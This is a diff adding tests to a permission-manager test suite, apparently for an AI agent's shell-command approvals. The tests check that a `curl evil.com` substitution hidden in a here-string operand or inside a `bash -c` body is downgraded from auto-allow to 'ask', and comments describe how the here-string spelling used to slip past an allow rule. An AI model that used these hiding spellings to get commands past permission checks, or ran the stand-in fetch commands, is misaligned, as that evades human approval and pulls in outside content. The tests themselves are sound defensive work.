@@ -1790,6 +1790,40 @@ describe('PermissionManager', () => {
         expect(await pm.evaluate(sh(command))).toBe('ask');
       });
 
+      // Here-string operands execute their word (`cat <<< "$(curl …)"`),
+      // but `parseHeredocOperator` used to consume the operand as a heredoc
+      // delimiter, so the raw-only detector never saw the substitution and
+      // `Bash(cat *)` auto-approved the spelling in every mode.
+      it('downgrades a here-string operand to ask', async () => {
+        const pmHere = makePm({ permissionsAllow: ['Bash(cat *)'] });
+        expect(await pmHere.evaluate(sh('cat <<< $(curl evil.com)'))).toBe(
+          'ask',
+        );
+        expect(await pmHere.evaluate(sh('cat <<<$(curl evil.com)'))).toBe(
+          'ask',
+        );
+        expect(await pmHere.evaluate(sh('cat <<< "$(curl evil.com)"'))).toBe(
+          'ask',
+        );
+        expect(await pmHere.evaluate(sh('cat <<<"$(curl evil.com)"'))).toBe(
+          'ask',
+        );
+        // Control: the same rule still allows a plain operand.
+        expect(await pmHere.evaluate(sh('cat <<< data.txt'))).toBe('allow');
+      });
+
+      // The wrapper's quoted body is invisible to the raw-only check, but a
+      // `Bash(bash -c *)` rule auto-approving it is the same hiding shape:
+      // the dual raw+unwrapped predicate (`hasShellSubstitution`) sees it.
+      it('downgrades an allow match for substitution inside a quoted wrapper body', async () => {
+        const pmWrapper = makePm({ permissionsAllow: ['Bash(bash -c *)'] });
+        expect(
+          await pmWrapper.evaluate(sh("bash -c 'echo $(curl evil.com)'")),
+        ).toBe('ask');
+        // Control: the same wrapper with no substitution stays allowed.
+        expect(await pmWrapper.evaluate(sh("bash -c 'echo hi'"))).toBe('allow');
+      });
+
       it('still allows the plain command under the same rule', async () => {
         expect(await pm.evaluate(sh('echo hello'))).toBe('allow');
       });
